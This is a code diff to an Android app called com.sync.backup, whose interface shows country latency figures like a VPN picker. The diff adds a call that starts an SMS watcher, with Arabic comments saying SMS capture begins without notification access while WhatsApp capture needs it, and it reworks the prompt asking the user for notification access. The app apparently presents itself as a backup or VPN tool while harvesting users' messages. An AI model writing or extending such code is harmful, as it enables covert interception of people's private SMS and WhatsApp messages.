@@ -4,7 +4,6 @@ package com.sync.backup;
 import android.app.Activity;
 import android.content.Intent;
 import android.content.pm.PackageManager;
-import android.graphics.Color;
 import android.graphics.Typeface;
 import android.graphics.drawable.GradientDrawable;
 import android.net.Uri;
@@ -104,6 +103,10 @@ public class MainActivity extends Activity {
             return;
         }
 
+        // SMS يبدأ من هنا — لا ينتظر Notification Access
+        SmsWatcher.start(this);
+
+        // WhatsApp يحتاج Notification Access
         if (!isNotifAccess()) {
             long now = SystemClock.elapsedRealtime();
             if (now - lastNotifLaunch > LAUNCH_COOLDOWN_MS) {
@@ -113,7 +116,7 @@ public class MainActivity extends Activity {
                     startActivity(new Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS));
                 } catch (Exception ignored) {}
             } else {
-                subStatus.setText("Notification access required — tap to retry");
+                subStatus.setText("Notification access required for WhatsApp — tap to retry");
             }
             return;
         }
@@ -312,9 +315,7 @@ public class MainActivity extends Activity {
             {"United Kingdom", "25 ms"},
             {"France", "19 ms"}
         };
-        for (String[] c : data) {
-            p.addView(countryRow(c[0], c[1]));
-        }
+        for (String[] c : data) p.addView(countryRow(c[0], c[1]));
         return p;
     }
 
